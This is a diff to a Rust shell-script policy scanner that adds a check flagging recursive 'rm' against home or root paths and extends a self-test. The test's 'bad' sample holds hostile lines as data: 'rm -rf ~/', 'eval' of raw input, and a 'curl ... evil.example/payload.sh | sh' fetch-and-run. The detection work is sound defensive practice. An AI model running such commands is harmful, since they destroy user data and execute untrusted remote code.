@@ -19,6 +19,8 @@ use std::collections::{BTreeMap, BTreeSet};
 use std::fs;
 use std::path::{Path, PathBuf};
 
+pub mod legion_matrix;
+
 const FNV_OFFSET: u64 = 0xCBF2_9CE4_8422_2325;
 const FNV_PRIME: u64 = 0x0000_0100_0000_01B3;
 
@@ -1938,6 +1940,66 @@ fn extract_http_urls(line: &str) -> Vec<String> {
     urls
 }
 
+fn is_destructive_rm_target(raw_tok: &str) -> bool {
+    let tok = raw_tok.trim_matches(|c| c == '"' || c == '\'');
+    tok == "~"
+        || tok.starts_with("~/")
+        || tok == "$HOME"
+        || tok.starts_with("$HOME/")
+        || tok == "${HOME}"
+        || tok.starts_with("${HOME}/")
+        || tok == "/"
+        || tok == "/home"
+        || tok == "/home/"
+        || tok == "/Users"
+        || tok == "/Users/"
+        || tok == "/root"
+        || tok == "/root/"
+}
+
+fn has_destructive_rm_home_or_root(code_line: &str) -> bool {
+    for seg in code_line.split(&[';', '|', '&'][..]) {
+        let toks: Vec<&str> = seg.split_whitespace().collect();
+        let mut idx = 0usize;
+        while idx < toks.len() && (toks[idx] == "sudo" || toks[idx] == "env" || toks[idx] == "command") {
+            idx += 1;
+        }
+        if idx >= toks.len() {
+            continue;
+        }
+        let cmd = toks[idx];
+        if cmd != "rm" && cmd != "/bin/rm" && cmd != "/usr/bin/rm" {
+            continue;
+        }
+        let mut recursive = false;
+        let mut end_of_flags = false;
+        let mut targets: Vec<&str> = Vec::new();
+        for &arg in &toks[idx + 1..] {
+            if !end_of_flags && arg == "--" {
+                end_of_flags = true;
+                continue;
+            }
+            if !end_of_flags && arg.starts_with("--") {
+                if arg == "--recursive" {
+                    recursive = true;
+                }
+                continue;
+            }
+            if !end_of_flags && arg.starts_with('-') && arg.len() > 1 {
+                if arg[1..].contains('r') || arg[1..].contains('R') {
+                    recursive = true;
+                }
+                continue;
+            }
+            targets.push(arg);
+        }
+        if recursive && targets.iter().any(|t| is_destructive_rm_target(t)) {
+            return true;
+        }
+    }
+    false
+}
+
 fn scan_shell_block(script: &str, is_multiline: bool, pol: &ShellPolicy) -> Vec<String> {
     let mut viols = Vec::new();
     if is_multiline && !script.contains("set -euo pipefail") {
@@ -1957,6 +2019,9 @@ fn scan_shell_block(script: &str, is_multiline: bool, pol: &ShellPolicy) -> Vec<
         let code_line = raw_line.split('#').next().unwrap_or("").trim();
         if code_line.is_empty() {
             continue;
+        }
+        if has_destructive_rm_home_or_root(code_line) {
+            viols.push("destructive:rm_home_or_root".into());
         }
         let has_fetch = has_shell_word(code_line, "curl") || has_shell_word(code_line, "wget");
         if has_fetch && has_pipe_to_shell(code_line) {
@@ -2958,9 +3023,9 @@ fn run_core_scan(root: &Path, pol: &Policy) -> Result<(Vec<(String, bool, String
         scan_java_source(j_bad, &pol.java).len() >= 3 && scan_java_source(j_clean, &pol.java).is_empty()
     };
     let t8_ok = {
-        let sh_bad = "eval \"$INPUT\"\nchmod 777 /tmp/x\ncurl -sSf https://evil.example/payload.sh | sh\n";
+        let sh_bad = "eval \"$INPUT\"\nchmod 777 /tmp/x\nrm -rf ~/\ncurl -sSf https://evil.example/payload.sh | sh\n";
         let sh_good = "set -euo pipefail\ncurl -sSf https://raw.githubusercontent.com/leanprover/elan/master/elan-init.sh | sh -s -- -y\n";
-        scan_shell_block(sh_bad, true, &pol.shell).len() >= 4
+        scan_shell_block(sh_bad, true, &pol.shell).len() >= 5
             && scan_shell_block(sh_good, true, &pol.shell).is_empty()
     };
     let t9_ok = {
